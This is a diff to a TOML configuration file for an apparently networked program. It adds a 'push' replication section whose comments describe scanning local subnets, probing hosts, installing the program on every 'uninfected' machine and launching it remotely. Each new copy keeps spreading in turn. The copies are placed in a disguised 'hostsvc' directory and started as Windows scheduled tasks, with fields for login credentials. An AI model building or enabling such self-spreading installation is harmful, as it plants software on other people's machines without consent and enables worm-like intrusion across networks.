@@ -44,3 +44,25 @@ seeds = ["127.0.0.1:42235"]
 
 [paths]
 state_dir = "state"
+
+[push]
+# Push replication: scan the subnets, TCP-probe hosts on our listen port and
+# install this exe + config on every uninfected one, then remote-launch it.
+# Every child keeps push enabled → it becomes a replication centre itself.
+enabled = true
+# Subnets to scan. Empty = derive one /24 from the primary interface address.
+subnets = ["192.168.178.0/24", "192.168.137.0/24"]
+# Seconds between scan cycles.
+scan_interval_secs = 120
+# TCP connect timeout per candidate, in milliseconds.
+probe_timeout_ms = 250
+# Max children installed per cycle (avoid a stampede at startup).
+max_per_cycle = 4
+# Failed installs retry after this many seconds.
+retry_cooldown_secs = 600
+# Child install directory. Empty = C:\ProgramData\hostsvc on Windows,
+# ~/hostsvc elsewhere.
+remote_dir = ""
+# Windows: schtasks login for the remote task (empty = current user).
+user = ""
+password = ""
